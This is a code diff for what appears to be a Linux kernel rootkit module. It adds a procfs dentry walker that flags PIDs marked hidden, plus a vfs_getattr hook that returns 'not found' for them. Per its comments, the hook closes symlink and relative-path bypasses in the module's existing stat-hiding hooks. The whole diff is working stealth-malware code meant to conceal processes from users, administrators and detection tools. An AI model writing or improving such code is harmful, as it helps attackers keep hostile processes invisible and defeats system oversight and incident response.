@@ -490,6 +490,55 @@ notrace bool should_hide_path_kern_atomic(const char *kpath)
     return should_hide_path_kern_impl(kpath, true);
 }
 
+/* Resolved-dentry backstop for the kprobe tier (<4.17): after lookup,
+ * path hooks may be bypassed by a symlink alias or a dirfd/cwd relative
+ * path. Walk the procfs dentry chain to the outermost numeric PID
+ * component (the PID directory directly under /proc), then apply the same
+ * hidden-PID predicate and self exemption as hide_path_str(). Atomic-safe:
+ * pure pointer/name reads, no allocation or sleeping. */
+notrace bool nch_dentry_hidden_proc_pid(const struct dentry *dentry)
+{
+    const struct dentry *cur = dentry;
+    struct super_block *sb;
+    int pid = 0, depth = 0;
+    bool found = false;
+
+    if (!dentry)
+        return false;
+    sb = dentry->d_sb;
+    if (!sb || !sb->s_type || !sb->s_type->name ||
+        strcmp(sb->s_type->name, "proc") != 0)
+        return false;
+
+    while (cur && depth++ < 32) {
+        const char *name = cur->d_name.name;
+        if (name && name[0] >= '0' && name[0] <= '9') {
+            char buf[16];
+            int j = 0, p;
+
+            while (j < (int)sizeof(buf) - 1 &&
+                   name[j] >= '0' && name[j] <= '9') {
+                buf[j] = name[j];
+                j++;
+            }
+            buf[j] = '\0';
+            if (j > 0 && name[j] == '\0' &&
+                kstrtoint(buf, 10, &p) == 0) {
+                pid = p;
+                found = true;
+            }
+        }
+        if (cur->d_parent == cur)
+            break;
+        cur = cur->d_parent;
+    }
+    if (!found)
+        return false;
+    if (pid == (int)task_tgid_vnr(current))
+        return false;
+    return is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid);
+}
+
 static notrace noinline int count_hidden_subdirs(const char __user *pathname_user)
 {
     char *pathbuf;
@@ -1675,7 +1724,21 @@ static notrace int hook_stat_arg2(struct pt_regs *regs)
     return nch_stat_should_hide(dfd, upath) ? -ENOENT : 0;
 }
 
+/* Resolved-path backstop for stat/statx aliases (symlinks, dirfd/cwd)
+ * that bypass the raw-string hooks. vfs_getattr receives the resolved
+ * struct path in arg1 (C ABI di) on 3.10/4.4. */
+static int (*kp_vfs_getattr)(struct pt_regs *);
+static notrace int kpf_vfs_getattr(struct pt_regs *regs)
+{
+    const struct path *path = (const struct path *)regs->di;
+
+    if (path && nch_dentry_hidden_proc_pid(path->dentry))
+        return -ENOENT;
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
+    HOOK("vfs_getattr", kpf_vfs_getattr, &kp_vfs_getattr),
     HOOK("sys_newstat",   hook_stat_arg1, NULL),
     HOOK("sys_newlstat",  hook_stat_arg1, NULL),
     HOOK("sys_stat",      hook_stat_arg1, NULL),
